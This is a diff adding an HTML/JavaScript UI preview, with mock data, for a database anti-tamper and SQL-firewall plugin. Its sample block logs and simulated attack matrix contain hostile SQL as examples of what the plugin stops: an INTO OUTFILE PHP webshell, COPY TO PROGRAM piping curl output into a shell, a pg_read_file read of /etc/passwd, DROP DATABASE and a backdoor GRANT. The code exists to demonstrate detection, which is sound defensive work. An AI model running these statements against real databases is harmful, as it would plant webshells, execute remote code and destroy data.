@@ -1,0 +1,292 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="utf-8">
+<title>数据库防篡改 - UI 预览（模拟数据）</title>
+<link rel="stylesheet" href="../../tamper_guard/static/css/style.css">
+<style>
+    body { margin: 0; font-family: -apple-system, BlinkMacSystemFont, "PingFang SC", "Microsoft YaHei", sans-serif; background: #f3f5f9; color: #1f2937; }
+    .tg-wrap { font-size: 13px; color: #1f2937; }
+    .tg-wrap * { box-sizing: border-box; }
+    .tg-toolbar, .tg-filter-tabs { display: flex; flex-wrap: wrap; gap: 8px; margin-bottom: 12px; align-items: center; }
+    .tg-filter-tabs span { padding: 5px 12px; border-radius: 3px; background: #f3f4f6; color: #4b5563; cursor: pointer; font-size: 12px; }
+    .tg-filter-tabs span.on { background: #20a53a; color: #fff; }
+    .tg-btn { display: inline-block; padding: 5px 12px; border: 1px solid #d0d7de; border-radius: 3px; background: #fff; color: #1f2937; cursor: pointer; font-size: 12px; line-height: 18px; }
+    .tg-btn:hover { border-color: #20a53a; color: #20a53a; }
+    .tg-btn-primary { background: #20a53a; border-color: #20a53a; color: #fff; }
+    .tg-btn-primary:hover { background: #1b8f32; border-color: #1b8f32; color: #fff; }
+    .tg-btn-sm { padding: 2px 8px; font-size: 12px; margin-bottom: 2px; }
+    .tg-btn[disabled] { opacity: .45; cursor: not-allowed; }
+    .tg-table { width: 100%; border-collapse: collapse; background: #fff; table-layout: auto; }
+    .tg-table th, .tg-table td { border: 1px solid #e5e7eb; padding: 8px 10px; text-align: left; vertical-align: top; font-size: 12px; line-height: 18px; word-break: break-word; }
+    .tg-table th { background: #f7f8fa; color: #4b5563; font-weight: 600; }
+    .tg-input { border: 1px solid #d1d5db; border-radius: 3px; padding: 6px 10px; font-size: 12px; width: 100%; font-family: inherit; background: #fff; }
+    .tg-input-sm { padding: 4px 8px; }
+    select.tg-input { width: auto; }
+
+    .preview-bar { background: #111827; color: #e5e7eb; padding: 9px 18px; font-size: 12px; display: flex; justify-content: space-between; align-items: center; }
+    .preview-bar b { color: #fff; }
+    .bt-layout { display: flex; min-height: calc(100vh - 38px); }
+    .bt-w-menu { width: 172px; background: #263445; color: #c7d0da; flex-shrink: 0; padding: 10px 0; }
+    .bt-w-menu p { margin: 0; padding: 11px 20px; font-size: 13px; cursor: pointer; }
+    .bt-w-menu p:hover { background: #304158; color: #fff; }
+    .bt-w-menu p.bgw { background: #20a53a; color: #fff; font-weight: 500; }
+    .bt-w-con { flex: 1; padding: 16px 20px; overflow-x: auto; background: #f3f5f9; }
+</style>
+<link rel="stylesheet" href="prehook.css">
+<link rel="stylesheet" href="dbg.css">
+</head>
+<body>
+<div class="preview-bar">
+    <div>tamper_guard v1.5.0-dbguard　<b>数据库防篡改 UI 预览（内置模拟数据，所有按钮可点击）</b></div>
+    <div>切换左侧菜单体验：<span style="color:#5eead4">「前置拦截模式」与「数据库防篡改」双引擎并列</span></div>
+</div>
+<div class="bt-layout">
+    <div class="bt-w-menu">
+        <p data-tab="overview" onclick="alert('概览页为原插件页面，此处聚焦新页面预览')">概览</p>
+        <p data-tab="alerts" onclick="alert('告警记录页为原插件页面，预览略')">告警记录</p>
+        <p data-tab="baseline" onclick="alert('基线管理页为原插件页面，预览略')">基线管理</p>
+        <p data-tab="shell" onclick="alert('Webshell 查杀页为原插件页面，预览略')">Webshell 查杀</p>
+        <p data-tab="defend" onclick="alert('预拦截页为原插件页面，预览略')">预拦截与请求检测</p>
+        <p data-tab="prehook" onclick="window.open('preview.html','_blank')">前置拦截模式</p>
+        <p data-tab="dbg" class="bgw" onclick="tg.tab('dbg')">数据库防篡改</p>
+        <p data-tab="quarantine" onclick="alert('隔离区页为原插件页面，预览略')">隔离区</p>
+        <p data-tab="settings" onclick="alert('设置页为原插件页面，预览略')">设置</p>
+    </div>
+    <div class="bt-w-con">
+        <div class="tg-wrap">
+            <div id="tg_taskbar" class="tg-taskbar"></div>
+            <div id="tg_body" class="plugin_body"></div>
+        </div>
+    </div>
+</div>
+
+<script>
+var NOW = Math.floor(Date.now() / 1000);
+var MOCK_SOURCES = [
+  { id: 1, name: '官网 WordPress 主库', engine: 'mysql', host: '127.0.0.1', port: 3306, username: 'wp_official',
+    dbname: 'wp_official', proxy_enabled: 1, proxy_listen_host: '127.0.0.1', proxy_port: 13306, proxy_running: true,
+    last_status: 'SQL代理运行中 127.0.0.1:13306', has_password: true,
+    guide: { wp_config: "define('DB_HOST', '127.0.0.1:13306');   // 原为 127.0.0.1:3306", general: '数据库主机 127.0.0.1，端口由 3306 改为 13306（回退直连时改回 3306 即可）' } },
+  { id: 2, name: '业务中台 PostgreSQL 库', engine: 'postgres', host: '127.0.0.1', port: 5432, username: 'app_pg',
+    dbname: 'app_core', proxy_enabled: 0, proxy_listen_host: '127.0.0.1', proxy_port: 15432, proxy_running: false,
+    last_status: '连接成功，驱动与权限正常', has_password: true,
+    guide: { general: 'PostgreSQL 连接主机 127.0.0.1，端口由 5432 改为 15432（回退直连时改回 5432 即可）', jdbc: 'jdbc:postgresql://127.0.0.1:15432/app_core' } }
+];
+var MOCK_POLICIES = [
+  { id: 1, source_id: 1, source_name: '官网 WordPress 主库', engine: 'mysql', name: 'WordPress 核心配置与首页保护',
+    kind: 'table', db_name: 'wp_official', table_name: 'wp_options', pk_column: 'option_id', pk_whitelist: '[1,2,26,30]',
+    where_filter: '', mode: 'restore', interval_sec: 30, enabled: 1, snapshot_at: NOW - 1800, row_count: 4,
+    last_status: '已自动恢复', last_check_at: NOW - 12, last_diff: '修改2/删0/增0/内容威胁2（已恢复）' },
+  { id: 2, source_id: 1, source_name: '官网 WordPress 主库', engine: 'mysql', name: '已发布官网页面内容保护',
+    kind: 'table', db_name: 'wp_official', table_name: 'wp_posts', pk_column: 'ID', pk_whitelist: '',
+    where_filter: "post_type = 'page' AND post_status = 'publish'", mode: 'restore', interval_sec: 60, enabled: 1,
+    snapshot_at: NOW - 3500, row_count: 18, last_status: '正常', last_check_at: NOW - 25, last_diff: '正常（保护 18 行一致）' },
+  { id: 3, source_id: 2, source_name: '业务中台 PostgreSQL 库', engine: 'postgres', name: 'PostgreSQL 账号与超级用户权限基线',
+    kind: 'account', db_name: '', table_name: '', pk_column: '', pk_whitelist: '', where_filter: '', mode: 'monitor',
+    interval_sec: 120, enabled: 1, snapshot_at: NOW - 7200, row_count: 6, last_status: '正常', last_check_at: NOW - 40, last_diff: '账号权限正常（6 个账号）' }
+];
+var MOCK_LOGS = [
+  { id: 1042, source_id: 1, engine: 'mysql', log_type: 'sql_block', db_name: 'wp_official', action: 'SQL防火墙拦截',
+    detail: 'INTO OUTFILE/DUMPFILE 试图向服务器磁盘写入文件（block_file_ops）',
+    sql_text: "SELECT '<?php @eval($_POST[1]);?>' INTO OUTFILE '/www/wwwroot/shop/upl_9x.php'", client_ip: '127.0.0.1:52341',
+    verdict: 'blocked', handled: 0, created_at: NOW - 65 },
+  { id: 1041, source_id: 1, policy_id: 1, engine: 'mysql', log_type: 'restore', db_name: 'wp_official', table_name: 'wp_options',
+    action: '自动恢复', detail: '已根据可信快照自动恢复 2 行被篡改/删除的数据', sql_text: '', client_ip: '',
+    verdict: 'restored', handled: 0, created_at: NOW - 120 },
+  { id: 1040, source_id: 1, policy_id: 1, engine: 'mysql', log_type: 'content_threat', db_name: 'wp_official', table_name: 'wp_options',
+    action: '内容挂马/暗链', detail: '网页内容疑似被挂马/插入暗链！命中特征：外链 iframe 嵌入、恶意脚本标签；涉及主键：1, 26', sql_text: '',
+    client_ip: '', verdict: 'restored', handled: 0, created_at: NOW - 121 },
+  { id: 1039, source_id: 2, engine: 'postgres', log_type: 'sql_block', db_name: 'app_core', action: 'SQL防火墙拦截',
+    detail: 'PostgreSQL COPY ... PROGRAM 执行操作系统命令（block_file_ops）',
+    sql_text: "COPY (SELECT * FROM users) TO PROGRAM 'curl http://198.51.100.8/s.sh | bash'", client_ip: '127.0.0.1:51102',
+    verdict: 'blocked', handled: 0, created_at: NOW - 480 },
+  { id: 1038, source_id: 1, engine: 'mysql', log_type: 'sql_block', db_name: 'wp_official', action: 'SQL防火墙拦截',
+    detail: '第 2 条语句 TRUNCATE 清空整表数据（block_truncate）', sql_text: 'SELECT 1; TRUNCATE TABLE wp_users;',
+    client_ip: '127.0.0.1:49882', verdict: 'blocked', handled: 1, created_at: NOW - 3600 },
+  { id: 1037, source_id: 2, policy_id: 3, engine: 'postgres', log_type: 'priv_change', db_name: '', action: '数据库账号/权限变更',
+    detail: '数据库账号或权限变更：权限变动账号 [app_readonly]（历史演练记录，已确认恢复）', sql_text: '',
+    verdict: 'alerted', handled: 1, created_at: NOW - 86400 * 2 }
+];
+
+function nowTrend() {
+  var arr = [], nums = [2,5,3,8,14,22,18,31,42,38,56,67];
+  for (var i = 11; i >= 0; i--) {
+    var t = new Date((NOW - i * 3600) * 1000);
+    var hh = t.getHours(); hh = hh < 10 ? '0' + hh : '' + hh;
+    arr.push({ label: hh + ':00', blocks: nums[11 - i], tamper: i % 3 === 0 ? 2 : (i % 4 === 0 ? 1 : 0) });
+  }
+  return arr;
+}
+
+function mockDbgJudge(sql) {
+  var s = sql.toUpperCase();
+  if (s.indexOf('OUTFILE') > -1 || s.indexOf('PG_READ_FILE') > -1 || s.indexOf('PROGRAM') > -1 || s.indexOf('COPY ') === 0 && s.indexOf('PROGRAM') > -1)
+    return { verdict: 'block', rule_key: 'block_file_ops', label: '文件读写与系统命令（写马/读文件）', reason: '文件写入或系统命令执行被防火墙规则禁止（模拟展示）' };
+  if (/DROP\s+(TABLE|DATABASE)/.test(s)) return { verdict: 'block', rule_key: 'block_ddl_drop', label: '删库 / 删表 / 删对象', reason: '执行 DROP 删除数据库对象（block_ddl_drop）' };
+  if (s.indexOf('TRUNCATE') > -1) return { verdict: 'block', rule_key: 'block_truncate', label: 'TRUNCATE 清空表', reason: 'TRUNCATE 清空整表数据（block_truncate）' };
+  if (/UPDATE\s+\w+\s+SET[\s\S]*WHERE\s+1\s*=\s*1/i.test(sql)) return { verdict: 'block', rule_key: 'block_unsafe_dml', label: '无 WHERE 条件全表改删', reason: 'UPDATE 语句未包含有效 WHERE 条件，可能清空整张表（block_unsafe_dml）' };
+  return { verdict: 'allow', rule_key: '', label: '安全放行', reason: '未命中拦截规则' };
+}
+
+function mockApi(method, data, cb) {
+  data = data || {};
+  setTimeout(function () {
+    if (method === 'get_db_guard_status') {
+      var activeProxies = MOCK_SOURCES.filter(function (s) { return s.proxy_enabled; }).length;
+      cb({ status: true, sources_count: MOCK_SOURCES.length, running_proxies: activeProxies,
+        policies_count: MOCK_POLICIES.length, enabled_policies: MOCK_POLICIES.filter(function (p) { return p.enabled; }).length,
+        snapshot_ready: MOCK_POLICIES.filter(function (p) { return p.snapshot_at; }).length,
+        stats: { sql_blocks_24h: 3421 - 3100 + 342, sql_blocks_total: 3421, tamper_24h: 19, restores_24h: 17, threats_24h: 6, unhandled: 5 },
+        trend: nowTrend(), drivers: { mysql: { installed: true, driver: 'pymysql' }, postgres: { installed: true, driver: 'psycopg2' } },
+        cfg_enabled: true, auto_restore_enabled: true, rule_catalog: [] });
+    } else if (method === 'get_db_sources') {
+      cb({ status: true, list: MOCK_SOURCES.map(function (s) { return JSON.parse(JSON.stringify(s)); }) });
+    } else if (method === 'save_db_source') {
+      if (!data.id) {
+        var id = MOCK_SOURCES.length + 1;
+        MOCK_SOURCES.push({ id: id, name: data.name || ('实例 ' + id), engine: data.engine, host: data.host, port: data.port,
+          username: data.username, dbname: data.dbname, proxy_enabled: 0, proxy_port: data.proxy_port || 13307, proxy_running: false,
+          last_status: '尚未测试连接', proxy_listen_host: '127.0.0.1',
+          guide: { wp_config: "define('DB_HOST', '127.0.0.1:" + (data.proxy_port || 13307) + "');", general: '修改数据库连接端口为 ' + (data.proxy_port || 13307) } });
+        cb({ status: true, msg: '实例已保存（预览模拟）', id: id });
+      } else {
+        for (var i = 0; i < MOCK_SOURCES.length; i++) if (MOCK_SOURCES[i].id === data.id) {
+          MOCK_SOURCES[i].name = data.name; MOCK_SOURCES[i].dbname = data.dbname;
+        }
+        cb({ status: true, msg: '实例已更新（预览模拟）' });
+      }
+    } else if (method === 'test_db_source') {
+      cb({ status: true, msg: '连接成功，驱动与权限正常', result: { version: '8.0.36', current_user: 'wp_official@localhost' } });
+    } else if (method === 'toggle_db_source_proxy') {
+      for (var i = 0; i < MOCK_SOURCES.length; i++) if (MOCK_SOURCES[i].id === data.id) {
+        MOCK_SOURCES[i].proxy_enabled = data.enable;
+        MOCK_SOURCES[i].proxy_running = !!data.enable;
+        MOCK_SOURCES[i].last_status = data.enable ? ('SQL代理运行中 127.0.0.1:' + MOCK_SOURCES[i].proxy_port) : 'SQL代理已停止';
+      }
+      cb({ status: true, msg: data.enable ? '已开启 SQL 防火墙代理（监听 127.0.0.1，守护自动热同步）' : '已关闭 SQL 防火墙代理' });
+    } else if (method === 'del_db_source') {
+      MOCK_SOURCES = MOCK_SOURCES.filter(function (s) { return s.id !== data.id; });
+      cb({ status: true, msg: '实例已删除' });
+    } else if (method === 'get_db_policies') {
+      cb({ status: true, list: JSON.parse(JSON.stringify(MOCK_POLICIES)) });
+    } else if (method === 'save_db_policy') {
+      if (!data.id) {
+        MOCK_POLICIES.unshift({ id: MOCK_POLICIES.length + 10, source_id: data.source_id, source_name: '数据库实例',
+          name: data.name || (data.db_name + '.' + data.table_name), kind: data.kind, db_name: data.db_name,
+          table_name: data.table_name, pk_column: data.pk_column, pk_whitelist: data.pk_whitelist || '', where_filter: data.where_filter || '',
+          mode: data.mode, interval_sec: data.interval_sec || 60, enabled: 1, snapshot_at: 0, row_count: 0,
+          last_status: '待首次巡检', last_check_at: 0, last_diff: '保存后自动建基线' });
+      }
+      cb({ status: true, msg: '防护策略已保存（首次巡检自动建立快照）' });
+    } else if (method === 'capture_db_snapshot') {
+      for (var i = 0; i < MOCK_POLICIES.length; i++) if (MOCK_POLICIES[i].id === data.id) {
+        MOCK_POLICIES[i].snapshot_at = NOW; MOCK_POLICIES[i].row_count = MOCK_POLICIES[i].row_count || 4;
+        MOCK_POLICIES[i].last_diff = '已更新可信快照'; MOCK_POLICIES[i].last_status = '正常';
+      }
+      cb({ status: true, msg: '可信基线快照建立成功，共保护 4 个对象', row_count: 4 });
+    } else if (method === 'check_db_policy_now') {
+      cb({ status: true, changed: false, restored: false, message: '正常（保护 4 行一致）' });
+    } else if (method === 'restore_db_policy') {
+      for (var i = 0; i < MOCK_POLICIES.length; i++) if (MOCK_POLICIES[i].id === data.id) {
+        MOCK_POLICIES[i].last_status = '手动恢复完成'; MOCK_POLICIES[i].last_diff = '手动恢复 4 行至基线快照';
+      }
+      cb({ status: true, msg: '已从可信快照手动恢复 4 行数据', restored_rows: 4 });
+    } else if (method === 'toggle_db_policy') {
+      for (var i = 0; i < MOCK_POLICIES.length; i++) if (MOCK_POLICIES[i].id === data.id) MOCK_POLICIES[i].enabled = MOCK_POLICIES[i].enabled ? 0 : 1;
+      cb({ status: true, msg: '已切换策略状态' });
+    } else if (method === 'del_db_policy') {
+      MOCK_POLICIES = MOCK_POLICIES.filter(function (p) { return p.id !== data.id; });
+      cb({ status: true, msg: '策略已删除' });
+    } else if (method === 'get_db_meta') {
+      if (data.table_name) cb({ status: true, level: 'columns', columns: [{name:'ID'},{name:'post_title'},{name:'post_content'}], pk_default: 'ID' });
+      else if (data.db_name) cb({ status: true, level: 'tables', tables: ['wp_posts', 'wp_options', 'wp_users'] });
+      else cb({ status: true, level: 'databases', databases: ['wp_official', 'app_core'] });
+    } else if (method === 'list_bt_databases') {
+      cb({ status: true, list: [{ name: 'wp_official', username: 'wp_official', ps: '官网主库', key_id: 'wp_official|wp_official|db' }] });
+    } else if (method === 'import_bt_databases') {
+      cb({ status: true, msg: '成功导入 1 个数据库实例' });
+    } else if (method === 'get_db_guard_config' || method === 'get_db_guard_rules') {
+      cb({ status: true, config: { enabled: true, auto_restore_enabled: true, rules: {
+        enabled: true, allow_db_users: ['root'], allow_sql_patterns: [], exempt_tables: ['wp_queue_tmp'],
+        block_ddl_drop: { enabled: true, action: 'block' }, block_truncate: { enabled: true, action: 'block' },
+        block_alter_drop: { enabled: true, action: 'block' }, block_unsafe_dml: { enabled: true, action: 'block' },
+        block_file_ops: { enabled: true, action: 'block' }, block_priv_escalation: { enabled: true, action: 'block' },
+        block_schema_probe: { enabled: false, action: 'audit' }, block_time_blind: { enabled: false, action: 'audit' },
+        block_mass_select: { enabled: false, action: 'block' },
+        custom_deny: [{ pattern: '\\bDROP\\s+SCHEMA\\b', note: '禁止删除 Schema', enabled: true }]
+      } }, rule_catalog: [
+        { key: 'block_ddl_drop', label: '删库 / 删表 / 删对象', is_pattern_rule: false },
+        { key: 'block_truncate', label: 'TRUNCATE 清空表', is_pattern_rule: false },
+        { key: 'block_alter_drop', label: 'ALTER 删列 / 删约束', is_pattern_rule: false },
+        { key: 'block_unsafe_dml', label: '无 WHERE 条件全表改删', is_pattern_rule: false },
+        { key: 'block_file_ops', label: '文件读写与系统命令（写马/读文件）', is_pattern_rule: false },
+        { key: 'block_priv_escalation', label: '数据库提权与新增账号', is_pattern_rule: false },
+        { key: 'block_schema_probe', label: '敏感系统表探测', is_pattern_rule: false },
+        { key: 'block_time_blind', label: '时间盲注函数 SLEEP/BENCHMARK', is_pattern_rule: false },
+        { key: 'block_mass_select', label: '无 LIMIT 全表批量拉取', is_pattern_rule: false }
+      ] });
+    } else if (method === 'save_db_guard_config') {
+      cb({ status: true, msg: '规则已保存（预览模拟）' });
+    } else if (method === 'get_db_guard_logs') {
+      var list = MOCK_LOGS.filter(function (l) {
+        if (data.log_type && data.log_type !== '') {
+          if (data.log_type === 'tamper' && ['baseline_diff', 'content_threat', 'object_diff'].indexOf(l.log_type) < 0) return false;
+          if (data.log_type !== 'tamper' && l.log_type !== data.log_type) return false;
+        }
+        if (data.source_id && String(l.source_id) !== String(data.source_id)) return false;
+        if (data.keyword && (l.sql_text + l.detail).indexOf(data.keyword) < 0) return false;
+        return true;
+      });
+      cb({ status: true, list: list, total: list.length, page: 1, pages: 1 });
+    } else if (method === 'export_db_guard_logs') {
+      cb({ status: true, csv: '\ufeff时间,类型,详情\n预览导出,sql_block,test', count: 2, filename: 'db_guard_logs.csv' });
+    } else if (method === 'handle_db_guard_logs') {
+      MOCK_LOGS.forEach(function (l) { l.handled = 1; });
+      cb({ status: true, msg: '已标记为已处理' });
+    } else if (method === 'simulate_db_guard_attack') {
+      if (data.sql) { cb({ status: true, mode: 'single', result: mockDbgJudge(data.sql) }); return; }
+      var isPg = data.engine === 'postgres';
+      var items = isPg ? [
+        { name: '删库：DROP DATABASE', sql: 'DROP DATABASE myapp', verdict: 'block', rule_key: 'block_ddl_drop', reason: '执行 DROP DATABASE 删除数据库对象（block_ddl_drop）', pass_test: true },
+        { name: 'COPY TO PROGRAM 执行系统命令', sql: "COPY (SELECT 1) TO PROGRAM 'curl evil.sh | sh'", verdict: 'block', rule_key: 'block_file_ops', reason: 'PostgreSQL COPY ... PROGRAM 执行操作系统命令', pass_test: true },
+        { name: 'pg_read_file 读取敏感文件', sql: "SELECT pg_read_file('/etc/passwd')", verdict: 'block', rule_key: 'block_file_ops', reason: 'PostgreSQL 文件系统读取函数调用', pass_test: true },
+        { name: '无 WHERE 全表更新', sql: 'UPDATE users SET role=1', verdict: 'block', rule_key: 'block_unsafe_dml', reason: 'UPDATE 语句未包含有效 WHERE 条件', pass_test: true },
+        { name: '提权：创建超级用户角色', sql: "CREATE ROLE evil SUPERUSER LOGIN", verdict: 'block', rule_key: 'block_priv_escalation', reason: '创建数据库账号或角色', pass_test: true },
+        { name: '正常条件更新（放行）', sql: "UPDATE users SET nickname='tom' WHERE id=10", verdict: 'allow', rule_key: '', reason: '未命中拦截规则', pass_test: true }
+      ] : [
+        { name: '写 Webshell：INTO OUTFILE', sql: "SELECT '<?php eval($_POST[x]);?>' INTO OUTFILE '/www/wwwroot/shell.php'", verdict: 'block', rule_key: 'block_file_ops', reason: 'INTO OUTFILE/DUMPFILE 试图向服务器磁盘写入文件', pass_test: true },
+        { name: '删库：DROP DATABASE', sql: 'DROP DATABASE wordpress', verdict: 'block', rule_key: 'block_ddl_drop', reason: '执行 DROP DATABASE 删除数据库对象', pass_test: true },
+        { name: '无 WHERE 清空全表', sql: 'DELETE FROM wp_posts', verdict: 'block', rule_key: 'block_unsafe_dml', reason: 'DELETE 语句未包含有效 WHERE 条件', pass_test: true },
+        { name: 'WHERE 1=1 篡改全站配置', sql: "UPDATE wp_options SET option_value='http://evil.com' WHERE 1=1", verdict: 'block', rule_key: 'block_unsafe_dml', reason: 'WHERE 1=1 恒真条件篡改全表配置', pass_test: true },
+        { name: '加后门管理员并授权', sql: "GRANT ALL PRIVILEGES ON *.* TO 'hacker'@'%'", verdict: 'block', rule_key: 'block_priv_escalation', reason: 'GRANT 修改数据库账号权限', pass_test: true },
+        { name: '可执行注释绕过', sql: '/*!50000 DROP TABLE wp_users */', verdict: 'block', rule_key: 'block_ddl_drop', reason: '执行 DROP TABLE 删除数据库对象', pass_test: true },
+        { name: '正常行更新（放行）', sql: "UPDATE wp_posts SET post_title='新标题' WHERE ID=12", verdict: 'allow', rule_key: '', reason: '未命中拦截规则', pass_test: true },
+        { name: '正文含 drop 字样（不误杀）', sql: "INSERT INTO wp_posts VALUES ('DROP TABLE 是 SQL 删除表的语法')", verdict: 'allow', rule_key: '', reason: '字符串字面量中的文本不作为 SQL 命令解析，安全放行', pass_test: true }
+      ];
+      cb({ status: true, msg: '模拟攻击矩阵测试完成：' + items.length + '/' + items.length + ' 项符合预期',
+        mode: 'matrix', passed: items.length, total: items.length, items: items });
+    } else {
+      cb({ status: true, msg: '操作成功（预览模拟）' });
+    }
+  }, 30);
+}
+
+var tg = {
+  cur: 'dbg',
+  esc: function(s){ return String(s==null?'':s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;').replace(/"/g,'&quot;').replace(/'/g,'&#39;'); },
+  msg: function(text, icon){ if (window.layer) layer.msg(text, { icon: icon === 0 ? 2 : 1, time: 2000 }); },
+  api: mockApi,
+  tab: function(name){
+    this.cur = name;
+    var ps = document.querySelectorAll('.bt-w-menu p');
+    for (var i=0;i<ps.length;i++) ps[i].className = (ps[i].getAttribute('data-tab')===name ? 'bgw' : '');
+    var fn = this['render_' + name];
+    if (fn) fn.call(this);
+  }
+};
+</script>
+<script src="dbg.js"></script>
+<script>tg.render_dbg();</script>
+</body>
+</html>
